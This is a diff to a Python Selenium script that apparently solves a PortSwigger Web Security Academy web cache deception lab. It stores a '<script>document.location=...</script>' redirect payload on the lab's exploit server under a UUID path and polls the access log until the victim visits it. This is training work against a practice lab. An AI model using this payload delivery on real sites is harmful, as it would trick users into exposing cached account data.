@@ -26,7 +26,7 @@ def click_visibly(driver, element, label):
     ActionChains(driver).move_to_element(element).pause(0.5).click().perform()
     print(f"Clicked: {label}")
 
-def main(lab_id=None, page_to_be_cached=None, exploit=True, soluzione:str=""):
+def main(lab_id=None, uuid=None, page_to_be_cached=None, exploit=True, soluzione:str=""):
     if len(sys.argv) != 2 and not lab_id:
         print(f"Usage: python {sys.argv[0]} LAB_ID")
         return 0
@@ -40,12 +40,13 @@ def main(lab_id=None, page_to_be_cached=None, exploit=True, soluzione:str=""):
     url = f"https://{lab_id}.web-security-academy.net/"
     driver = webdriver.Chrome()
     driver.set_window_size(800, 600)
+    driver.set_window_position(670, 355)
+
     if exploit:
         try:
             driver.get(url)
             print(f"Opened: {driver.current_url}")
             print(f"Page title: {driver.title}")
-            lab_handle = driver.current_window_handle
             go_to = WebDriverWait(driver, 10).until(
                 EC.element_to_be_clickable(
                     (
@@ -75,6 +76,26 @@ def main(lab_id=None, page_to_be_cached=None, exploit=True, soluzione:str=""):
 
             print(f"Exploit Server page: {driver.current_url}")
 
+            file_textarea = WebDriverWait(driver, 10).until(
+                EC.element_to_be_clickable(
+                    (
+                        By.XPATH,
+                        "//label[normalize-space(.)='File:' or normalize-space(.)='File']"
+                        "/following::textarea[1]",
+                    )
+                )
+            )
+            highlight_element(driver, file_textarea, "File textarea")
+            ActionChains(driver).move_to_element(file_textarea).click().perform()
+            file_textarea.clear()
+            
+            file = f'/{uuid}'
+            
+            file_textarea.send_keys(file)
+            print(f"Replaced the Body textarea contents with {file}.")
+
+            time.sleep(3)  # Wait for the textarea to update before clicking the store button
+
             body_textarea = WebDriverWait(driver, 10).until(
                 EC.element_to_be_clickable(
                     (
@@ -91,7 +112,7 @@ def main(lab_id=None, page_to_be_cached=None, exploit=True, soluzione:str=""):
             body = f'<script>document.location={page_to_be_cached}</script>'
             
             body_textarea.send_keys(body)
-            print(f"Replaced the Body textarea contents with \'<script>document.location='{lab_id}.web-security-academy.net/my-account/wcd.js'</script>'.")
+            print(f"Replaced the Body textarea contents with {body}.")
 
             time.sleep(3)  # Wait for the textarea to update before clicking the store button
 
@@ -147,15 +168,6 @@ def main(lab_id=None, page_to_be_cached=None, exploit=True, soluzione:str=""):
 
             found = False
 
-            initial_text = driver.find_element(By.TAG_NAME, "body").text
-            initial_hits = sum(
-                1
-                for line in initial_text.splitlines()
-                if '"GET /exploit' in line and "(Victim)" in line
-            )
-
-            print("In attesa che la vittima visiti /exploit...")
-
             while not found:
                 time.sleep(2)
                 driver.refresh()
@@ -163,15 +175,16 @@ def main(lab_id=None, page_to_be_cached=None, exploit=True, soluzione:str=""):
                 current_hits = sum(
                     1
                     for line in log_entries.splitlines()
-                    if '"GET /exploit' in line and "(Victim)" in line
+                    if f'"GET /{uuid}' in line
                 )
-                if current_hits > initial_hits:
+                if current_hits > 0:
                     found = True
                     break
 
-            print("La vittima ha visitato /exploit!")
             print("closing the browser in 1 seconds...")
             time.sleep(1)
+        except:
+            print("not reachable")
         finally:
             driver.quit()
     
